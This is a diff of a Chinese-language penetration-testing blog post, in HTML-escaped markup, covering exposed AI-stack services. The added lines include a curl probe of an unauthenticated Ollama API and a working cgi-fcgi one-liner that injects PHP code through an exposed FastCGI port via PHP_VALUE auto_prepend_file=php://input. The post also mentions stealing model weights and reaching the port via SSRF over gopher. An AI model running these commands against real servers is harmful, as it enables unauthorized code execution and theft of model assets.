@@ -36,6 +36,8 @@
 &lt;/h2&gt;&lt;p&gt;&lt;code&gt;/api/tags&lt;/code&gt; 直接返回本地模型清单，&lt;code&gt;/api/pull&lt;/code&gt; 能拉任意模型（顺便把磁盘占满），&lt;code&gt;/api/delete&lt;/code&gt; 能删，&lt;code&gt;/api/generate&lt;/code&gt; 能白嫖算力。模型权重就在磁盘上（&lt;code&gt;~/.ollama/models&lt;/code&gt;），能读文件就能整包拿走。&lt;/p&gt;
 &lt;p&gt;风险排序：&lt;strong&gt;模型资产泄露 &amp;gt; 算力被盗 &amp;gt; 数据被删&lt;/strong&gt;。企业自己微调的模型，价值往往比服务器本身高。&lt;/p&gt;
 &lt;p&gt;判法就一句：请求 &lt;code&gt;/api/tags&lt;/code&gt;，返回 JSON 列表即未授权可达。&lt;/p&gt;
+&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s -m &lt;span class="m"&gt;5&lt;/span&gt; http://10.x.x.x:11434/api/tags&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;返回 &lt;code&gt;{&amp;quot;models&amp;quot;:[...]}&lt;/code&gt;，里面的名字就是这台机器上的全部模型。&lt;/p&gt;
 &lt;h2 id="langflow两年三个洞全是未认证"&gt;Langflow：两年三个洞，全是未认证
 &lt;/h2&gt;&lt;table&gt;
 &lt;thead&gt;
@@ -217,11 +219,9 @@
 &lt;/table&gt;
 &lt;p&gt;第三条最容易被忽略：&lt;code&gt;auto_prepend_file=php://input&lt;/code&gt; 属于 include 语义，&lt;code&gt;allow_url_include=Off&lt;/code&gt; 时打不通。&lt;/p&gt;
 &lt;h2 id="打点的最小流程"&gt;打点的最小流程
-&lt;/h2&gt;&lt;p&gt;不用写脚本，一条命令就够验证：&lt;code&gt;cgi-fcgi&lt;/code&gt; 或 gopher 隧道把下面四个参数发过去。&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;SCRIPT_FILENAME=/var/www/html/index.php
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;PHP_VALUE=auto_prepend_file=php://input
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;REQUEST_METHOD=POST
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;（请求体）&amp;lt;?php echo &amp;#34;ok&amp;#34;; ?&amp;gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;/h2&gt;&lt;p&gt;不用写脚本。装一个 &lt;code&gt;cgi-fcgi&lt;/code&gt;（macOS/Linux 的 &lt;code&gt;libfcgi-bin&lt;/code&gt; 包里有），把四个参数当环境变量传进去，请求体从标准输入送：&lt;/p&gt;
+&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;echo&lt;/span&gt; &lt;span class="s1"&gt;&amp;#39;&amp;lt;?php echo &amp;#34;ok&amp;#34;; ?&amp;gt;&amp;#39;&lt;/span&gt; &lt;span class="p"&gt;|&lt;/span&gt; &lt;span class="nv"&gt;SCRIPT_FILENAME&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;/var/www/html/index.php &lt;span class="nv"&gt;PHP_VALUE&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="nv"&gt;auto_prepend_file&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;php://input &lt;span class="nv"&gt;REQUEST_METHOD&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;POST cgi-fcgi -bind -connect 10.x.x.x:9000&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;四个参数的分工：&lt;code&gt;SCRIPT_FILENAME&lt;/code&gt; 指定执行哪个脚本，&lt;code&gt;PHP_VALUE&lt;/code&gt; 改预加载文件，&lt;code&gt;REQUEST_METHOD=POST&lt;/code&gt; 才能让 &lt;code&gt;php://input&lt;/code&gt; 读到请求体，请求体就是那段 PHP 代码。&lt;/p&gt;
 &lt;p&gt;回显出现 &lt;code&gt;ok&lt;/code&gt; 就说明这条链成立。真实环境里通常没有直连条件，而是从 SSRF 走 gopher 打到 9000——这和 &lt;a class="link" href="https://www.souljian.cn/p/751088187/" &gt;SSRF 打 Redis&lt;/a&gt; 是同一个思路，只是协议换成了 FastCGI。&lt;/p&gt;
 &lt;h2 id="配置暴露比漏洞更好用"&gt;配置暴露：比漏洞更好用
 &lt;/h2&gt;&lt;p&gt;很多机器打不进去，但能读出一堆东西：&lt;/p&gt;
